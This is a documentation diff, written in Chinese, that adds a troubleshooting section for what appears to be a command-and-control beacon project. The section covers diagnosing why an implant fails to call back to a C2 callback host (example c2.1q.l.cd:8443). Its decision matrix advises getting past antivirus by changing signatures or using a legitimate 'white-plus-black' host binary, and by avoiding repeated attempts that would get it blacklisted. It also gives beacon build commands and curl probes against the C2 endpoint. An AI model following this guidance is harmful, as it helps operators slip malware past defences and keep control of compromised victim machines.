@@ -254,3 +254,49 @@ python tools/pe_deps.py <agent.exe>        # 依赖只有 KERNEL32+msvcrt
 python tools/sig_audit.py <agent.exe>      # RICH 有、段名无 .rodata/.idata
 sh tools/check-mingw-toolchain.sh          # Linux 上 clang 交叉链齐全
 ```
+---
+
+## 9. 同一 exe「A 机能上线、B 机不能」怎么排查
+
+先用脚本一次性出判定表（只读、不联网扫描）：
+
+```powershell
+powershell -ExecutionPolicy Bypass -File tools/agent-triage.ps1 `
+    -AgentPath C:\Users\x\Desktop\agent.x64.exe `
+    -Callback <域名>:<端口>            # 例如 c2.1q.l.cd:8443
+```
+
+六项检查：样本本体（大小/哈希/段/导入 DLL）→ 进程能否起（含退出码含义）→ 杀软是否动手
+（Defender 事件日志 + 已注册 AV）→ DNS/TCP/代理 → 虚拟化状态（反模拟器误判风险）→ 结论。
+
+### 判定矩阵
+
+| 现象 | 最可能原因 | 处理 |
+|---|---|---|
+| 进程秒退，退出码 `0xC0000135` | 缺 DLL（UCRT 或 `libstdc++-6.dll`） | `python tools/pe_deps.py` 确认；换 v1.2-88+ 产物 |
+| 进程秒退，`0xC0000005` / `0xC0000409` | 崩溃 / 被反模拟器门或杀软 `TerminateProcess` | 用 `-NoAntiEmu` 构建做对照；看 Defender 记录 |
+| 进程存活但不上线 | 连不出去（DNS/代理/防火墙/端口） | 第 4 项 FAIL 就是它；`curl -sk https://<域名>:<端口>/<uri> -d AAAA` 对照 |
+| 进程存活、TCP 通、仍不上线 | 服务端侧问题 | 服务端 `ss -lntp` 看端口是否真绑上；`tcpdump -ni any port <端口>` 看请求有没有到 |
+| 只在装了杀软的机器失败 | AV 拦截（不报毒也拦） | 换签名/白加黑宿主；同机别反复试（会被拉黑） |
+| 只在虚拟机失败 | 反模拟器门误判（TSC/Hyper-V） | `tools\build-beacon-local.ps1 ... -NoAntiEmu` 出对照版验证 |
+
+### 常用的三条对照实验（一次只改一个变量）
+
+```powershell
+# ① 关反模拟器门（验证是否误判）
+tools\build-beacon-local.ps1 -Transport http -Arch x64 -Format Exe -Clang -NoAntiEmu
+
+# ② 换非 clang 构建（验证是否与代码骨架/CRT 有关）
+tools\build-beacon-local.ps1 -Transport http -Arch x64 -Format Exe
+
+# ③ 最短网络路径（在失败机器上直接打服务端）
+curl.exe -sk -X POST https://<域名>:<端口>/api/v1/status -H "X-Request-Id: test" -d AAAA -o NUL -w "%{http_code}\n"
+```
+
+服务端侧对称检查（区分「请求到达但被丢」与「根本没到」）：
+
+```bash
+ss -lntp | grep -E ':<端口>'                 # 端口真的在 LISTEN？
+tcpdump -ni any port <端口> -c 20            # 失败机器重试时是否看到 SYN
+journalctl -u adaptix -f                     # 若已装成服务
+```
